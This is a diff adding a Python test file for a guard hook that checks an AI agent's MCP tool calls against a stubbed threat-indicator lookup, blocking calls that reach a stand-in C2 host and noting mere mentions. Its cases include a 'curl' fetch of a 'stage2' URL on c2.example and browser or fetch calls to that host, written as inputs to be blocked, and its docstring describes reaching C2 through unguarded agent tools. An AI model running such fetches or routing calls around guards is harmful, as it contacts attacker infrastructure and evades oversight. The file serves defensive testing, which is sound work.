@@ -1,0 +1,103 @@
+#!/usr/bin/env python3
+"""
+0.1.9: MCP tool calls are checked, reach vs mention, like Bash.
+
+WHY: the guard hooked Bash, WebFetch and Write/Edit only, so a browser/fetch MCP tool reached
+a known C2 unchecked: the same shell-avoidance TunnelVX (MalwareTech, 2026-12) uses on EDR.
+
+Reserved values only (RFC 6761 / RFC 5737). _lookup is stubbed: no DB, no network.
+"""
+import importlib.util
+import io
+import os
+import sys
+from contextlib import redirect_stderr
+
+spec = importlib.util.spec_from_file_location(
+    "guard", os.path.join(os.path.dirname(__file__), "..", "scripts", "nullcone-guard.py")
+)
+guard = importlib.util.module_from_spec(spec)
+spec.loader.exec_module(guard)
+
+DOM = "c2.example"
+URL = "https://c2.example/stage2"
+WSS = "wss://c2.example/api/streams/v1/data"
+LOW = "noisy.example"                    # listed, but only by an unverified source
+BAD = {DOM, URL, WSS, LOW}
+calls = []
+
+
+def fake_lookup(value):
+    calls.append(value)
+    if value not in BAD:
+        return None
+    return {"value": value, "severity": 9, "confidence": 95, "confidence_score": 0.51,
+            "confidence_tier": "unverified" if value == LOW else "community",
+            "blockable": value != LOW, "family": "TestFam",
+            "ioc_type": "url" if "://" in value else "domain", "tags": ["t"]}
+
+
+guard._lookup = fake_lookup
+
+
+def run(tool, tool_input):
+    """'block', 'note' or 'pass'."""
+    err = io.StringIO()
+    try:
+        with redirect_stderr(err):
+            guard.handle_mcp(tool, tool_input)
+    except SystemExit as e:
+        return "block" if e.code == 2 else f"exit {e.code}"
+    return "note" if "NULLCONE NOTE" in err.getvalue() else "pass"
+
+
+CASES = [
+    ("mcp__playwright__browser_navigate", {"url": URL}, "block", "browser navigate reaches"),
+    ("mcp__fetch__fetch", {"url": WSS, "max_length": 5000}, "block", "a ws(s) fetch reaches"),
+    ("mcp__x__http_request", {"method": "GET", "endpoint": f"http://{DOM}/x"}, "block", "endpoint key"),
+    ("mcp__x__connect", {"server_host": DOM}, "block", "host-shaped key, snake_case"),
+    ("mcp__x__open", {"options": {"targets": [{"note": "x", "link": URL}]}}, "block", "nested + list"),
+    ("mcp__x__anything", {"q": URL}, "block", "a value that is nothing but a URL reaches"),
+    ("mcp__shell__run", {"command": f"curl -s {URL}"}, "block", "command field classified like Bash"),
+    ("mcp__shell__run", {"command": f"grep {DOM} capture.log"}, "note", "local read only mentions"),
+    ("mcp__search__web_search", {"query": f"what is {DOM} malware"}, "note", "a search query mentions"),
+    ("mcp__docs__create", {"content": f"# Report\nThe C2 was {DOM}, see {URL} for details."}, "note",
+     "document body mentions"),
+    ("mcp__playwright__browser_navigate", {"url": f"https://{LOW}/"}, "note", "unverified: reach is noted"),
+    ("mcp__plugin_nullcone_nullcone__lookup_ioc", {"value": URL}, "pass", "Nullcone's own tools are skipped"),
+    ("mcp__nullcone__submit_ioc", {"value": DOM, "url": URL}, "pass", "Nullcone's own tools are skipped"),
+    ("mcp__fetch__fetch", {"url": "https://docs.example.org/page"}, "pass", "clean URL passes"),
+]
+
+
+def main() -> int:
+    fails = []
+    for tool, inp, want, why in CASES:
+        got = run(tool, inp)
+        if got != want:
+            fails.append(f"{tool} {inp}: expected {want}, got {got} ({why})")
+    # Nullcone's own tools make no lookups at all.
+    calls.clear()
+    run("mcp__nullcone__lookup_ioc", {"value": URL})
+    if calls:
+        fails.append(f"nullcone tool made lookups: {calls}")
+    # Free-text lookups are capped; a reaching value is checked even past the cap.
+    calls.clear()
+    text = " ".join(f"host{i}.example.net" for i in range(60))
+    run("mcp__docs__create", {"content": text, "url": URL})
+    if URL not in calls or len(calls) > guard._MCP_MAX_MENTION_LOOKUPS + 2:
+        fails.append(f"lookup cap: {len(calls)} lookups, reaching URL checked={URL in calls}")
+    total = len(CASES) + 2
+    if fails:
+        print(f"FAIL {len(fails)}/{total}\n  " + "\n  ".join(fails))
+        return 1
+    print(f"PASS {total}/{total} MCP tool cases")
+    return 0
+
+
+def test_mcp_tools():
+    assert main() == 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
